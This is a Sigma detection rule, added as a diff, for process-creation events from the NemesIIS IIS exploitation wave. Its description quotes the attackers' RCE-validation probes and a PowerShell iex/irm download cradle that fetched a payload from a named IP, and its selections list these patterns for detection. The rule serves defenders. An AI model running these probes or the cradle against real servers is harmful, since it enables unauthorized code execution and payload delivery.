@@ -1,0 +1,65 @@
+title: NemesIIS Observed Validation and Staging Command Lines
+id: 0b26b31c-c248-494c-949e-20cd109b7eac
+status: test
+description: |
+  Detects the exact command lines observed in the wild during the
+  NemesIIS (CVE-2026-142748) mass exploitation wave of 2026-12-09, as
+  published by Field Effect MDR from real victim telemetry:
+  (A) an arithmetic RCE-validation probe, "whoami&echo RCE:&set /a
+  <random 8-digit number>-1", whose output proves code execution to an
+  automated scanner; (B) a marker probe, "echo HG<8 hex chars> &&
+  whoami"; (C) encoded PowerShell spawned by w3wp.exe, the staging
+  shape used before payload delivery; and (D) the format-operator
+  download cradle "iex(irm('http:{0}{0}<ip>{0}x' -f [char]47))" that
+  fetched and executed a payload in memory from 149.104.111.71. These
+  are fingerprints of the live campaign tooling, not of the
+  vulnerability itself: expect them to age as tooling changes, and
+  expect variants. The behavioural rules in this pack are the durable
+  layer; this rule is the high-fidelity tripwire for the current wave.
+references:
+  - https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748
+  - https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-142748
+author: Byoungwook Park
+date: 2026/12/09
+tags:
+  - attack.initial_access
+  - attack.t1190
+  - attack.execution
+  - attack.t1059.003
+  - attack.t1059.001
+  - attack.defense_evasion
+  - attack.t1027.010
+  - attack.command_and_control
+  - attack.t1105
+logsource:
+  category: process_creation
+  product: windows
+detection:
+  selection_probe_arithmetic:
+    CommandLine|contains|all:
+      - 'echo RCE:'
+      - 'set /a'
+  selection_probe_marker:
+    CommandLine|contains|all:
+      - 'echo HG'
+      - 'whoami'
+  selection_encoded_powershell:
+    ParentImage|endswith: '\w3wp.exe'
+    Image|endswith: '\powershell.exe'
+    CommandLine|contains:
+      - '-EncodedCommand'
+      - '-enc '
+      - '-ec '
+  selection_download_cradle:
+    CommandLine|contains|all:
+      - 'iex'
+      - 'irm('
+  selection_download_cradle_format_op:
+    CommandLine|contains:
+      - "'-f[char]47"
+      - '-f [char]47'
+      - "'-f[char] 47"
+  condition: 1 of selection_*
+falsepositives:
+  - Defender, scanner and researcher validation of the same public proof-of-concept tooling produces these command lines deliberately. Confirm whether the activity is an authorized validation before treating it as an intrusion; the host, the parent process and what ran next separate a test from the campaign.
+level: high
